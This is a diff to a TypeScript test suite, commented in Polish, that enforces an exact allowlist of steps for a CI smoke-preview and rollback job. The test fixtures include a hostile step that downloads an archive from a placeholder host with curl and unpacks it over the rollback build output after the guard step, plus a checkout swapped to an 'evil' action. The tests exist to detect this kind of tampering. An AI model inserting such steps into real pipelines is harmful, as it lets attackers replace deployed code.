@@ -96,6 +96,32 @@ const IF_WYCOFANIA = [
 const SEKRETY_ACCESS = ['CF_ACCESS_CLIENT_ID', 'CF_ACCESS_CLIENT_SECRET'];
 const KROKI_Z_ACCESS = ['smoke', 'smoke_po'];
 /**
+ * MIX-2739 (uwaga U1 MIX-2726, allowlista): dokładna lista i kolejność kroków joba smoke-preview.
+ * Podpis kroku: `id:<id>`, a krok bez id: `uses:<akcja bez wersji>` albo `run:<polecenie>`.
+ * Dodatkowy krok w dowolnym miejscu (np. między strażnikiem Turnstile a wgraniem, który podmienia
+ * wycofanie/dist po sprawdzeniu), brak kroku albo inna kolejność = naruszenie.
+ */
+const KROKI_SMOKE = [
+  'uses:actions/checkout',
+  'uses:actions/setup-node',
+  'id:smoke',
+  'id:wybor',
+  'id:checkout_wyc',
+  'id:pobranie_wyc',
+  'id:token_wyc',
+  'id:commit_wycofanie',
+  'id:straznik_wyc',
+  'id:wycofanie',
+  'id:smoke_po',
+  'run:node scripts/preview-rollback.mjs alarm',
+];
+const podpisKroku = (k: Krok): string =>
+  k.id !== undefined
+    ? `id:${k.id}`
+    : k.uses !== undefined
+      ? `uses:${k.uses.replace(/@.*$/, '')}`
+      : `run:${k.run ?? ''}`;
+/**
  * Ocena warunku `if` kroku w zakresie, jaki używa job smoke-preview: koniunkcja `failure()` i
  * `steps.<id>.outcome == '<wynik>'`. Każda inna forma = wyjątek (test nie zgaduje znaczenia).
  */
@@ -457,6 +483,9 @@ function naruszeniaSmoke(w: Workflow): string[] {
   if (p && krokiPreview(w).find(jestWdrozeniem)?.id !== 'deploy')
     bledy.push(`${JOB_PREVIEW}: wdrożenie bez id deploy`);
   const kroki = z.steps ?? [];
+  const podpisy = kroki.map(podpisKroku);
+  if (JSON.stringify(podpisy) !== JSON.stringify(KROKI_SMOKE))
+    bledy.push(`${e}: lista kroków inna niż allowlista (${podpisy.join(', ')})`);
   for (const k of kroki)
     if ('continue-on-error' in k) bledy.push(`${e}: krok „${k.name}” nieblokujący`);
   const i = (pred: (k: Krok) => boolean) => kroki.findIndex(pred);
@@ -2316,6 +2345,82 @@ describe('ci.yml: MIX-2726 test dymny Preview i wycofanie', () => {
     ],
   ])('%s', (_n, f, oczekiwane) => {
     expect(zmien(f)).toContain(oczekiwane);
+  });
+
+  // MIX-2739 (uwaga U1 MIX-2726): allowlista listy i kolejności kroków joba smoke-preview.
+  describe('MIX-2739: allowlista kroków smoke-preview', () => {
+    const ALLOW = 'job testu dymnego: lista kroków inna niż allowlista';
+    const maAllow = (b: string[]) => b.some((x) => x.startsWith(`${ALLOW} (`));
+    const wstaw = (w: Workflow, i: number, k: Krok) => smokeKroki(w).splice(i, 0, k);
+    const PODMIANA: Krok = {
+      name: '♻️ Odświeżenie dist',
+      if: IF_PO_WYBORZE,
+      run: 'curl -sSfL https://example.invalid/dist.tgz | tar -xz -C wycofanie/dist',
+    };
+
+    it('bliźniak: prawdziwy plik ma dokładnie listę z allowlisty, w tej kolejności', () => {
+      const w = wczytaj();
+      expect(smokeKroki(w).map(podpisKroku)).toEqual(KROKI_SMOKE);
+      expect(maAllow(naruszeniaSmoke(w))).toBe(false);
+    });
+
+    it('V6: krok po strażniku Turnstile podmieniający wycofanie/dist łapie TYLKO allowlista', () => {
+      const b = zmien((w) => {
+        const s = smokeKroki(w);
+        wstaw(w, s.findIndex((k) => k.id === 'straznik_wyc') + 1, structuredClone(PODMIANA));
+      });
+      expect(b).toHaveLength(1);
+      expect(maAllow(b)).toBe(true);
+      expect(b[0]).toContain('id:straznik_wyc, run:curl -sSfL');
+    });
+
+    it.each(KROKI_SMOKE.map((_p, i) => i).concat(KROKI_SMOKE.length))(
+      'dodatkowy krok na pozycji %i = naruszenie',
+      (i) => {
+        for (const k of [
+          structuredClone(PODMIANA),
+          { name: 'z id', id: 'dodatkowy', if: IF_PO_WYBORZE, run: 'true' },
+          { name: 'akcja', uses: 'actions/cache@v4' },
+        ])
+          expect(maAllow(zmien((w) => wstaw(w, i, k)))).toBe(true);
+      },
+    );
+
+    it.each<[string, (w: Workflow) => void]>([
+      ['brak checkout', (w) => smokeKroki(w).splice(0, 1)],
+      ['brak setup-node', (w) => smokeKroki(w).splice(1, 1)],
+      ['brak alarmu', (w) => smokeKroki(w).pop()],
+      [
+        'zamiana kolejności checkout i setup-node',
+        (w) => smokeKroki(w).splice(0, 2, smokeKroki(w)[1], smokeKroki(w)[0]),
+      ],
+      [
+        'zamiana kolejności token_wyc i commit_wycofanie',
+        (w) => {
+          const s = smokeKroki(w);
+          const a = s.findIndex((k) => k.id === 'token_wyc');
+          s.splice(a, 2, s[a + 1], s[a]);
+        },
+      ],
+      ['checkout z innej akcji', (w) => (smokeKroki(w)[0].uses = 'evil/checkout@v7')],
+      ['id dodane do kroku bez id', (w) => (smokeKroki(w)[1].id = 'setup')],
+      ['zmienione id kroku', (w) => (krok(w, 'smoke_po').id = 'smoke_po2')],
+      [
+        'duplikat id strażnika',
+        (w) => wstaw(w, 9, { ...structuredClone(PODMIANA), id: 'straznik_wyc' }),
+      ],
+      ['alarm innym poleceniem', (w) => (smokeKroki(w).at(-1)!.run = `${RUN_ALARM} || true`)],
+    ])('%s = naruszenie allowlisty', (_n, f) => {
+      expect(maAllow(zmien(f))).toBe(true);
+    });
+
+    it('bliźniak: inna nazwa i inna wersja akcji kroku bez id nie zmienia podpisu', () => {
+      const b = zmien((w) => {
+        smokeKroki(w)[0].name = 'Checkout (repo)';
+        smokeKroki(w)[1].uses = 'actions/setup-node@v8';
+      });
+      expect(maAllow(b)).toBe(false);
+    });
   });
 
   it('bliźniak W3/W4/B1: prawdziwe kroki przechodzą (sekrety Access tylko w smoke i smoke_po)', () => {
